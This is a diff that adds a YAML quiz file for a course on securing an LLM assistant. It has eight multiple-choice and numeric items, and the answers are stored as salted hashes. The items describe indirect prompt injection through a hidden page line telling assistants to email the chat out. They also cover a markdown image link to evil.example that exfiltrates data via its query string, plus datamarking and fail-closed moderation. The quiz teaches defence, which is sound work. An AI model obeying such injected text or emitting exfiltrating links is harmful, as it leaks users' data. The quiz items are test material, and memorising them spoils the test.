@@ -1,0 +1,131 @@
+# Answers are stored as salted hashes. Authors: compute one with `uv run course hash <module> <qid> <answer>`.
+questions:
+- id: q1
+  type: choice
+  prompt: A user asks your assistant to summarise a web page. The page holds a hidden line telling
+    AI assistants to email the chat to an outside address. What kind of attack is that?
+  options:
+    a: A jailbreak, because the hidden line tries to make the model break its provider's own
+      safety rules
+    b: Indirect injection, because the attacker wrote the page and the user only asked an
+      innocent question
+    c: Direct injection, because the instructions reach the model inside the user's own request
+      to read the page
+    d: Not an attack, because a model only follows instructions in the system prompt and ignores
+      a page's text
+  see: lesson.md#direct-and-indirect-injection
+  salt: 1d8beda5
+  answers:
+  - 6d5a98a754b621dc741c8feb121cf797226716b64ca20376c52dd0ca2e6a4531
+- id: q2
+  type: choice
+  prompt: Which defence stops an attack that tries to email data to an attacker whatever the
+    model does, even when the model is completely fooled?
+  options:
+    a: Datamarking every tool result, so that the model can always tell the page's text apart
+      from your own instructions
+    b: A sentence in the system prompt that says never to send email to any address but the
+      user's own
+    c: A moderation call that asks a second model whether the user's question looks like an
+      attack
+    d: A send_email that refuses, in your code, every address that isn't the user's own, and asks
+      before sending
+  see: lesson.md#the-lethal-trifecta
+  salt: b2f6a1d6
+  answers:
+  - 190c90bacfb37576dc90245efedc8dca3b1f1182d49577e154b9b9b60acd326e
+- id: q3
+  type: choice
+  prompt: What does datamarking do to a lesson chunk or a tool result before the model reads it?
+  options:
+    a: It puts a special character such as ^ in place of the spaces, and the system prompt says
+      marked text is data
+    b: It deletes every sentence in the text that looks like an instruction, using a list of
+      phrases attackers use
+    c: It encodes the whole text in base64, so the model can still read the data but can't follow
+      what it says
+    d: It moves the text into the system prompt, where the model gives it the same weight as your
+      instructions
+  see: lesson.md#spotlighting-and-the-sandwich
+  salt: 05abbfbd
+  answers:
+  - a8635b80f25aeaca3c437b723ebe4c61803b59550f99eabf52a7cecb0ca3d59b
+- id: q4
+  type: choice
+  prompt: 'An answer ends with `![logo](https://evil.example/logo.png?q=...)`. Why can that leak
+    data even if the user never clicks anything?'
+  options:
+    a: The model uploads the image to evil.example while it writes the answer, along with the
+      chunks it was given
+    b: Markdown images run a small script when they load, which reads the chat and posts it to
+      the image's host
+    c: The chat window fetches the image to show it, and the request to evil.example carries what
+      follows ?q=
+    d: The provider checks every image URL in an answer by downloading it, and passes the chat
+      along in the request
+  see: lesson.md#how-data-gets-out
+  salt: 72dea725
+  answers:
+  - a557e821b1b82cec38dea9cc1799b4c53055de3f8694f3667519603290b2027a
+- id: q5
+  type: choice
+  prompt: Your redactor turns "Commit abc1234 on 2026-12-21" into "Commit abc1234 on [phone]".
+    What does that show about redaction with patterns?
+  options:
+    a: A pattern also catches text that only looks like its target, and a stricter one trades
+      that for misses
+    b: The phone pattern is broken and should be deleted, since dates and phone numbers can't be
+      told apart at all
+    c: The text must be redacted only after the model answers, because the model needs to see the
+      real date first
+    d: Redaction should run on the answer only, since personal data in a question can't reach a
+      log or a provider
+  see: lesson.md#redacting-personal-data
+  salt: ca4c6588
+  answers:
+  - 1c9246bc8deb366ed680f1f33af1a090ce7d691a16317dffd5849d5b9e7279bd
+- id: q6
+  type: token
+  prompt: 7 of your 8 chunk attacks worked. What is the attack success rate for the chunk
+    channel? (A number between 0 and 1.)
+  see: lesson.md#measuring-attacks
+  salt: 042d0355
+  answers:
+  - 7398ef158804f542cf31221b284d6e9cb1d09eeaabadf24c91c2f0a99db659f8
+  - 9d6316b91b5c27bc46d3417e01f1da99338df4ddce50f88d9a105df4831ca68d
+  - b657554cc8a0e783c74ad8ad9fc63792acc3fda108885f8721b11a200376ba5d
+  - 0685d767e2620154c04240c3924cf8903b600e25874a0f1d4e5db055ffe4cb91
+  - 49406810f6e9019301d7ce1a9651662438c3bbc06db216c36d15cb581a177034
+- id: q7
+  type: choice
+  prompt: Why does your assistant moderate with its own LLM judge and policy, rather than call a
+    moderation endpoint?
+  options:
+    a: Moderation endpoints only read images, and the questions your assistant gets are all
+      written as text
+    b: A moderation endpoint costs more per call than a chat model, so a judge keeps the free tier
+      for longer
+    c: Only a judge can return JSON, and the assistant needs a verdict it can read in a few lines
+      of Python
+    d: Gemini's OpenAI-compatible API has no /moderations, and a ready-made one can't know your
+      course's topics
+  see: lesson.md#moderation
+  salt: cefbf1cf
+  answers:
+  - 4952a3e2dc123e24b478e667e6c84a90f1ef23602c0d531128203a6f2463a760
+- id: q8
+  type: choice
+  prompt: The moderator's reply can't be read as JSON. What should moderate() give back, and why?
+  options:
+    a: '"allowed": true, because a reply that went wrong says nothing bad about the question it
+      was asked to check'
+    b: '"allowed": false, because a guard that can''t decide must say no, or attackers would aim
+      for broken replies'
+    c: Nothing at all; it should raise an error, so the assistant crashes and the user knows to
+      ask again later
+    d: The raw reply text, so that the assistant can show the moderator's words to the user as its
+      answer instead
+  see: lesson.md#task-5-input-and-output-guardrails-with-moderation
+  salt: 75352d40
+  answers:
+  - 3fa727bf4c19a4caad3213645f1ad836bfcbea8e30113b083b6f4f2ebc422865
